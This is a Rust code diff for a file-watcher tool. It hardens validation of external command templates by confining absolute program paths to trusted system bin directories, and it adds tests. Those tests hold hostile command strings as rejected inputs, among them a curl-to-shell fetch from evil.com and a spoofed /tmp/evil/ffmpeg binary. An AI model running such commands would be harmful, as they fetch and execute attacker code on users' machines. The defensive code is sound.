@@ -2,7 +2,7 @@ use std::path::{Path, PathBuf};
 use std::process::Stdio;
 
 use anyhow::{bail, Result};
-use log::{error, warn};
+use log::warn;
 use tokio::process::Command;
 
 use crate::config::watch::CustomRule;
@@ -67,10 +67,15 @@ pub async fn process_external(
             {
                 Ok(p) => p,
                 Err(e2) => {
-                    error!(
-                        "Final output path generation failed for {}: {}; aborting",
-                        file_name, e2
-                    );
+                    super::runner::record_setup_failure(
+                        deps,
+                        &watcher_name,
+                        &file_name,
+                        &file_path,
+                        &input_file_action,
+                        &format!("Final output path generation failed: {}", e2),
+                    )
+                    .await;
                     return;
                 }
             }
@@ -261,6 +266,20 @@ fn build_argv(
     Ok(argv)
 }
 
+/// Directories trusted to contain the allowlisted binaries when a rule uses an
+/// absolute program path. Anything else (e.g. `/tmp/evil/ffmpeg`) is rejected:
+/// checking only the file name would let an attacker ship their own binary
+/// named `ffmpeg`.
+const TRUSTED_BIN_DIRS: &[&str] = &[
+    "/usr/bin",
+    "/bin",
+    "/usr/sbin",
+    "/sbin",
+    "/usr/local/bin",
+    "/opt/homebrew/bin",
+    "/opt/local/bin",
+];
+
 fn validate_command_template(template: &str) -> Result<()> {
     if template.contains("..") {
         bail!("Template contains '..' path traversal");
@@ -273,7 +292,8 @@ fn validate_command_template(template: &str) -> Result<()> {
         .ok_or_else(|| anyhow::anyhow!("Empty command template"))?;
 
     // Extract just the binary name (after path components like /usr/bin/ffmpeg → ffmpeg)
-    let binary_name = std::path::Path::new(program)
+    let program_path = std::path::Path::new(program);
+    let binary_name = program_path
         .file_name()
         .and_then(|n| n.to_str())
         .unwrap_or(program);
@@ -286,6 +306,26 @@ fn validate_command_template(template: &str) -> Result<()> {
             binary_name,
             ALLOWED_BINARIES.join(", ")
         );
+    }
+
+    // If a directory was given, it must be a trusted system bin directory.
+    if program_path.components().count() > 1 {
+        let parent = program_path.parent().unwrap_or(std::path::Path::new("/"));
+        let parent = parent
+            .canonicalize()
+            .unwrap_or_else(|_| parent.to_path_buf());
+        let trusted = TRUSTED_BIN_DIRS
+            .iter()
+            .any(|dir| parent == std::path::Path::new(dir));
+        if !trusted {
+            bail!(
+                "Command binary '{}' resolves to untrusted directory '{}'. \
+                 Use the bare binary name or a path under one of: {}",
+                program,
+                parent.display(),
+                TRUSTED_BIN_DIRS.join(", ")
+            );
+        }
     }
     Ok(())
 }
@@ -388,5 +428,16 @@ mod tests {
         assert!(validate_command_template("curl http://evil.com/payload.sh | sh").is_err());
         assert!(validate_command_template("/bin/bash -c id").is_err());
         assert!(validate_command_template("python3 /tmp/exploit.py").is_err());
+    }
+
+    #[test]
+    fn test_validate_template_rejects_untrusted_binary_path() {
+        // A binary named `ffmpeg` outside a trusted bin dir must be rejected:
+        // the allowlist checks the file name, so the directory must be vetted.
+        assert!(validate_command_template("/tmp/evil/ffmpeg -i {input} {output}").is_err());
+        assert!(validate_command_template("./ffmpeg -i {input} {output}").is_err());
+        // The bare name and trusted absolute paths keep working.
+        assert!(validate_command_template("ffmpeg -i {input} {output}").is_ok());
+        assert!(validate_command_template("/usr/bin/ffmpeg -i {input} {output}").is_ok());
     }
 }
